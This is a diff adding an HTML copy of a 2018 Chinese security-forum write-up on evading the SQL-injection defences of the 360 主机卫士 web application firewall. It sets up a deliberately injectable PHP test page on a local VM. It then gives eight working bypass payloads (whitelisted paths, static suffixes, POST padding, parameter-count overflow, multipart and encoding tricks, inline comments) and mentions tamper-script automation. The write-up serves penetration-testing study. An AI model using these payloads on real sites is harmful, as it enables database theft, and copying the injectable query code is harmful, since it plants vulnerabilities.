@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Bypass 360主机卫士SQL注入防御（多姿势）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Bypass 360主机卫士SQL注入防御（多姿势）</h1>
+
+<div class="meta">
+
+作者：Bypass
+
+<br>
+
+发布时间：2018-05-20 13:59:04
+
+<br>
+
+浏览：29775
+
+&nbsp;&nbsp;
+
+评论：45
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Bypass 360主机卫士SQL注入防御（多姿势）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-05-20 13:59:04</span>
+<span class="meta_comments"><a href="articles-45943.html#comments">45</a></span>
+                        <span class="meta_author"><a href="members-profile-12068.html" title="Bypass" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Bypass</a></span>
+                        <span class="meta_eyes">29775</span>
+                        <span class="meta_thumbs_up">25</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h3>0x00 前言</h3>
+<p>上一篇文章 《<a href="https://www.t00ls.com/thread-45736-1-1.html" target="_blank">Bypass ngx_lua_waf SQL注入防御（多姿势）</a> 》有幸被管理加精，激发了我做技术分享的热情。</p>
+<p>这里立个flag，如果这一篇文章也有幸被加精，就努力多找几款WAF，写成一个Bypass系列，彻底贯彻我的id。</p>
+<p>在服务器客户端领域，曾经出现过一款360主机卫士，目前已停止更新和维护，官网都打不开了，但服务器中依然经常可以看到它的身影。</p>
+<p>从半年前测试的虚拟机里面，翻出了360主机卫士Apache版的安装包，就当做是一个纪念版吧。</p>
+<p>这边主要分享一下几种思路，Bypass 360主机卫士SQL注入防御。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052013475f69412ebcfd7fc6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052013475f69412ebcfd7fc6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>0x01 环境搭建</h3>
+<p>360主机卫士官网：<a href="https://www.t00ls.com/" target="_blank">http://zhuji.360.cn</a></p>
+<p>软件版本：360主机卫士Apache 纪念版</p>
+<p>测试环境：phpStudy</p>
+<p>本地构造SQL注入点：</p>
+<p>$id=$_REQUEST['id'];</p>
+<p>$query = "SELECT * FROM admin WHERE id = $id ";</p>
+<h3>0x02 WAF测试</h3>
+<p>因zhuji.360.cn站点已关闭，拦截界面为空白，抓包先放一张拦截图：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/180520134798e8caccfe63066f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/180520134798e8caccfe63066f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势一：网站后台白名单</h4>
+<p>在360主机卫士客户端设置中存在默认网站后台白名单，如图：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052013480230731f3501c2ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052013480230731f3501c2ae.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用PHP中的PATH_INFO问题，随便挑选一个白名单加在后面，可成功bypass。</p>
+<p><code>/test.php/admin?id=1 union select 1,2,schema_name from information_schema.SCHEMATA</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201348b4e76c205c345561.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201348b4e76c205c345561.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势二：静态资源</h4>
+<p>当文件后缀名为js、jpg、png等静态资源后缀请求，类似白名单机制，waf为了检测效率，直接略过这样一些静态资源文件名后缀的请求。</p>
+<p><code>/test.php/1.png?id=1 union select 1,2,schema_name from information_schema.SCHEMATA</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052013492297bf7ff7d0983a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052013492297bf7ff7d0983a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势三：缓冲区溢出</h4>
+<p>当Post大包时，WAF在处理测试向量时超出了其缓冲区长度，超过检测内容长度将会直接Bypass，如果正常用户上传一些比较大的文件，WAF每个都检测的话，性能就会被耗光。</p>
+<p>基于这些考虑，POST 大包溢出的思路可成功Bypass。</p>
+<p><code>http://192.168.204.128/test.php</code></p>
+<p><code>POST：id=1 and (select 1)=(Select 0xAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA) union select 1,2,schema_name from information_schema.SCHEMATA</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201350e671324ea5f67fd8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201350e671324ea5f67fd8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势四：uri参数溢出</h4>
+<p>这种溢出的形式，我称它为uri参数溢出。比如某WAF，默认情况下只能获取前100个参数进行检测，当提交第101个参数时，那么，将无法对攻击者提交的第100个以后的参数进行有效安全检测，从而绕过安全防御。</p>
+<p>经测试，当提交的参数个数超过97个，可进行union select 查询，再增加对关键字from的绕过，可成功Bypass。</p>
+<p><code>http://192.168.204.128/test.php</code></p>
+<p><code>POST：id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp; id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1&amp;id=1  union select 1,2,schema_name %0a/*!from*/information_schema.SCHEMATA</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052013516f8629ec1fc73727.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052013516f8629ec1fc73727.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势五：GET+POST</h4>
+<p>一个历史久远的逻辑问题了，当同时提交GET、POST请求时，进入POST逻辑，而忽略了GET请求的有害参数输入,可轻易Bypass。</p>
+<p><code>/test.php?id=1 union select 1,2,schema_name from information_schema.SCHEMATA</code></p>
+<p><code>POST：aaa</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/180520135107df237e22e5b2df.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/180520135107df237e22e5b2df.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势六：multipart/form-data格式</h4>
+<p>将Post、Get数据包转为上传multipart/form-data格式数据包，利用协议解析的差异，从而绕过SQL防御。</p>
+<p><code>------WebKitFormBoundaryACZoaLJJzUwc4hYM</code></p>
+<p><code>Content-Disposition: form-data; name="id"</code></p>
+<p><code>1 union /*!select*/ 1,2,schema_name【这里使用Enter换行】</code></p>
+<p><code>from information_schema.SCHEMATA</code></p>
+<p><code>------WebKitFormBoundaryACZoaLJJzUwc4hYM--</code></p>
+<p>如果转换数据包进行绕过呢？
+首先，新建一个html页面：</p>
+<p><code>&lt;html&gt;</code>
+<code>&lt;head&gt;&lt;/head&gt;</code>
+<code>&lt;body&gt;</code></p>
+<p><code>&lt;form action="http://192.168.204.128/test.php" method="post" enctype="multipart/form-data"&gt;</code></p>
+<p><code>&lt;input type="text" name="id"&gt;</code></p>
+<p><code>&lt;input type="submit"&gt;</code></p>
+<p><code>&lt;/form&gt;</code></p>
+<p><code>&lt;/body&gt;</code>
+<code>&lt;/html&gt;</code></p>
+<p>然后，在浏览器打开并在输入框中输入参数，抓包发送到Repeater，进一步构造Payload获取数据。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/180520135273dc26be74d00ca2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/180520135273dc26be74d00ca2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势七：编码绕过</h4>
+<p>客户端对Payload进行编码，服务端能够自动进行解码，这时候就考验WAF的编码解码能力了，如果WAF不能进行有效解码还原攻击向量，可能导致绕过，<strong>常见编码如URL编码、unicode编码（IIS）、宽字节编码等。</strong></p>
+<p>这个地方虽然URL编码也能绕过获取数据，主要是因为WAF对POST的防御规则太过于松散，union select 随便绕，select from 用%0a就可以解决，主要分享一下编码绕过的思路。</p>
+<p><code>/test.php?id=1</code></p>
+<p><code>POST：id=1 %55nion %53elect/*!1,2,schema_name %0aFROM information_schema.SCHEMATA*/</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201353f71471d02fd971eb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201353f71471d02fd971eb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势八：%0a+内联注释</h4>
+<p>利用Mysql数据库的一些特性，绕过WAF的防御规则，最终在数据库中成功执行了SQL，获取数据。</p>
+<p><code>http://192.168.204.128/test.php</code></p>
+<p><code>POST：id=1 union%0a/*!12345select*/ 1,2,schema_name%0a/*!12345from*/information_schema.SCHEMATA</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201356162fcf0e3c569a00.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201356162fcf0e3c569a00.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>0x03 自动化Bypass</h3>
+<p>​   当测试出绕过WAF SQL注入防御的技巧后，可通过编写tamper脚本实现自动化注入。</p>
+<p>以姿势八：%0a+内联注释为例，主要是针对union select from等关键字替换，Payload中的部分关键字可能会被waf拦截，需要一步步调试，测试，总结规律。</p>
+<p>tamper脚本：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052014129d9157cbeb66c0a5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052014129d9157cbeb66c0a5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>加载tamper脚本，可成功获取数据</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201357fb7a48b964ff3e7e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201357fb7a48b964ff3e7e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>这边也分享一下，另一个比较简单的自动化注入的方法，就是使用超级SQL注入工具，利用这边提供的注入绕过模块，结合日志中心的测试记录，可以很方便的进行调试，然后保存绕过模板，方便下次调用。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/18052013579a16d38f634f5f61.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/18052013579a16d38f634f5f61.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用前面的关键字符进行替换，自动化注入获取数据库数据：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1805/1805201358e5472b073ab98298.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1805/1805201358e5472b073ab98298.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>0x04 END</h3>
+<p>​   分享了几种有意思的绕过思路，主要利用了WAF层的逻辑问题，数据库层的一些特性，服务器层编码解析、参数获取的差异。其中借鉴和学习了不少前辈们的思路，受益匪浅。</p>
+<p>学习，沉淀，总结，分享，周而复始。欢迎各位大佬前来探讨。</p>
+<p>自评TCV：1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12068.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Bypass</span></a><span class="posts">26篇文章</span><span class="posts">415篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">一个网络安全爱好者，对技术有着偏执狂一样的追求。<br>
+<br>
+欢迎关注个人微信公众号：Bypass--</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
